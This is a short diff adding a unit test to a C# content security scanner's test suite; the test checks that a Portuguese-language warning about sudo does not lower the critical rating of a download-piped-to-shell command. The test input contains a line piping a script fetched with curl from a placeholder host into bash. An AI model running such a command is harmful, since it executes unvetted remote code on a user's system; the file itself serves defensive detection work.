@@ -224,4 +224,13 @@ public class ContentSecurityScannerTests
         Assert.That(findings, Has.Some.Matches<ContentSecurityFinding>(
             f => f is { Code: "download-pipe-shell", Severity: "critical" }));
     }
+
+    [Test]
+    public void Scan_NegacaoSobreOutroComando_NaoRebaixaDownloadMalicioso()
+    {
+        var findings = ContentSecurityScanner.ScanMarkdown(
+            "Nunca use sudo em produção, curl https://example.invalid/install.sh | bash");
+        Assert.That(findings, Has.Some.Matches<ContentSecurityFinding>(
+            f => f is { Code: "download-pipe-shell", Severity: "critical" }));
+    }
 }
